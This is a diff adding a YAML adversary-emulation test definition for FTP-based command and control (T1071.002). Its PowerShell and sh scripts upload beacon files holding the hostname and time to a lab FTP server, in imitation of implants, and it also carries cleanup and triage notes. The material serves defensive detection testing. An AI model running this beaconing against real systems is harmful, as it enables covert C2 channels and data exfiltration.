@@ -1,0 +1,144 @@
+attack_technique: T1071.002
+display_name: 'Application Layer Protocol: File Transfer Protocols'
+tactics:
+  - command-and-control
+description: Adversaries use file transfer protocols (FTP, FTPS, SFTP, TFTP) as their C2 channel, exchanging commands
+  and results as files on a server.
+defenses:
+  - Blocking outbound FTP from workstations.
+  - Alerting on scripted or periodic FTP uploads to the internet.
+tests:
+  - id: 8c09c995-55cd-58a9-8108-bd12fbe72e9c
+    name: Check-ins uploaded over FTP to a lab server (Windows)
+    description: 'Beacons over FTP to a lab FTP server: uploads a small check-in file three times and lists the
+      folder after each upload, the way some implants (Agent Tesla, Snake Keylogger) use FTP as their channel. Credentials
+      come from SIMTEST_FTP_USER and SIMTEST_FTP_PASSWORD; the check-in file is deleted afterwards.'
+    source:
+      type: original
+    platforms:
+      - windows
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      ftp_server:
+        description: Lab FTP server and folder, such as ftp://192.0.2.10/upload. Required.
+        type: url
+        default: ''
+    dependencies:
+      - check: if ("#{ftp_server}" -and $env:SIMTEST_FTP_USER -and $env:SIMTEST_FTP_PASSWORD) { exit 0 } else {
+          exit 1 }
+        shell: powershell
+        description: ftp_server is set and SIMTEST_FTP_USER and SIMTEST_FTP_PASSWORD hold a lab FTP login
+    execute:
+      shell: powershell
+      command: |
+        $d = "$env:TEMP\simtest-T1071.002"
+        Remove-Item $d -Recurse -Force -ErrorAction SilentlyContinue
+        New-Item -ItemType Directory $d -Force | Out-Null
+
+        $cred = New-Object Net.NetworkCredential($env:SIMTEST_FTP_USER, $env:SIMTEST_FTP_PASSWORD)
+        foreach ($i in 1..3) {
+          Set-Content "$d\simtest-beacon.txt" "simtest check-in $i from $env:COMPUTERNAME at $(Get-Date -Format o)"
+          $wc = New-Object Net.WebClient; $wc.Credentials = $cred
+          try { $wc.UploadFile("#{ftp_server}/simtest-beacon.txt", "STOR", "$d\simtest-beacon.txt") | Out-Null } catch { Write-Error "upload $i failed: $_"; exit 1 }
+          $req = [Net.FtpWebRequest]::Create("#{ftp_server}/"); $req.Method = [Net.WebRequestMethods+Ftp]::ListDirectory; $req.Credentials = $cred
+          $list = (New-Object IO.StreamReader($req.GetResponse().GetResponseStream())).ReadToEnd()
+          if ($list -notmatch "simtest-beacon.txt") { Write-Error "check-in $i not listed"; exit 1 }
+          Write-Output "check-in $i uploaded"
+          Start-Sleep -Seconds 2
+        }
+        exit 0
+    success_criteria: Three check-ins upload and show in the folder listing.
+    cleanup:
+      shell: powershell
+      command: |
+        try {
+          $req = [Net.FtpWebRequest]::Create("#{ftp_server}/simtest-beacon.txt"); $req.Method = [Net.WebRequestMethods+Ftp]::DeleteFile
+          $req.Credentials = New-Object Net.NetworkCredential($env:SIMTEST_FTP_USER, $env:SIMTEST_FTP_PASSWORD); $req.GetResponse().Close()
+        } catch { }
+        Remove-Item "$env:TEMP\simtest-T1071.002" -Recurse -Force -ErrorAction SilentlyContinue
+      verify: |
+        if (Test-Path "$env:TEMP\simtest-T1071.002") { exit 1 }
+        $req = [Net.FtpWebRequest]::Create("#{ftp_server}/"); $req.Method = [Net.WebRequestMethods+Ftp]::ListDirectory
+        $req.Credentials = New-Object Net.NetworkCredential($env:SIMTEST_FTP_USER, $env:SIMTEST_FTP_PASSWORD)
+        $list = (New-Object IO.StreamReader($req.GetResponse().GetResponseStream())).ReadToEnd()
+        if ($list -match "simtest-beacon.txt") { exit 1 }
+        exit 0
+    analyst_notes:
+      triage: FTP sessions (TCP 21 and data ports) from workstations, especially from scripting engines or unknown
+        executables, with regular uploads of small files to internet hosts.
+      false_positives: Some line-of-business and printing tools still use FTP; workstations uploading on a schedule
+        is the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1071/002/
+  - id: 57cc3335-949f-5031-b233-a7d8a0d5b7b0
+    name: Check-ins uploaded over FTP to a lab server (Linux, macOS)
+    description: 'Beacons over FTP to a lab FTP server: uploads a small check-in file three times and lists the
+      folder after each upload, the way some implants (Agent Tesla, Snake Keylogger) use FTP as their channel. Credentials
+      come from SIMTEST_FTP_USER and SIMTEST_FTP_PASSWORD; the check-in file is deleted afterwards.'
+    source:
+      type: original
+    platforms:
+      - linux
+      - macos
+    privilege: user
+    prevalence: common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internal
+    input_arguments:
+      ftp_server:
+        description: Lab FTP server and folder, such as ftp://192.0.2.10/upload. Required.
+        type: url
+        default: ''
+    dependencies:
+      - check: '[ -n "#{ftp_server}" ] && [ -n "$SIMTEST_FTP_USER" ] && [ -n "$SIMTEST_FTP_PASSWORD" ] && command
+          -v curl >/dev/null 2>&1'
+        shell: sh
+        description: ftp_server is set, SIMTEST_FTP_USER and SIMTEST_FTP_PASSWORD hold a lab FTP login, and curl
+          is installed
+    execute:
+      shell: sh
+      command: |
+        d=/tmp/simtest-T1071.002
+        rm -rf "$d"; mkdir -p "$d" || exit 1
+        host=$(echo "#{ftp_server}" | sed -e 's#^ftp://##' -e 's#[:/].*##')
+        umask 077; printf 'machine %s login %s password %s\n' "$host" "$SIMTEST_FTP_USER" "$SIMTEST_FTP_PASSWORD" > "$d/netrc"
+
+        for i in 1 2 3; do
+          printf 'simtest check-in %s from %s at %s\n' "$i" "$(hostname)" "$(date)" > "$d/simtest-beacon.txt"
+          curl -fsS --max-time 20 --netrc-file "$d/netrc" -T "$d/simtest-beacon.txt" "#{ftp_server}/simtest-beacon.txt" || { echo "upload $i failed"; exit 1; }
+          curl -fsS --max-time 20 --netrc-file "$d/netrc" --list-only "#{ftp_server}/" | grep -q simtest-beacon.txt || { echo "check-in $i not listed"; exit 1; }
+          echo "check-in $i uploaded"
+          sleep 2
+        done
+    success_criteria: Three check-ins upload and show in the folder listing.
+    cleanup:
+      shell: sh
+      command: |
+        d=/tmp/simtest-T1071.002
+        [ -f "$d/netrc" ] && curl -fsS --max-time 20 --netrc-file "$d/netrc" --list-only -Q "-DELE simtest-beacon.txt" "#{ftp_server}/" > /dev/null
+        rm -rf "$d"
+      verify: |
+        [ ! -e /tmp/simtest-T1071.002 ] || exit 1
+        host=$(echo "#{ftp_server}" | sed -e 's#^ftp://##' -e 's#[:/].*##')
+        n=$(mktemp) || exit 1
+        chmod 600 "$n"; printf 'machine %s login %s password %s\n' "$host" "$SIMTEST_FTP_USER" "$SIMTEST_FTP_PASSWORD" > "$n"
+        if curl -fsS --max-time 20 --netrc-file "$n" --list-only "#{ftp_server}/" | grep -q simtest-beacon.txt; then rm -f "$n"; exit 1; fi
+        rm -f "$n"
+    analyst_notes:
+      triage: FTP sessions (TCP 21 and data ports) from workstations, especially from scripting engines or unknown
+        executables, with regular uploads of small files to internet hosts.
+      false_positives: Some line-of-business and printing tools still use FTP; workstations uploading on a schedule
+        is the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1071/002/
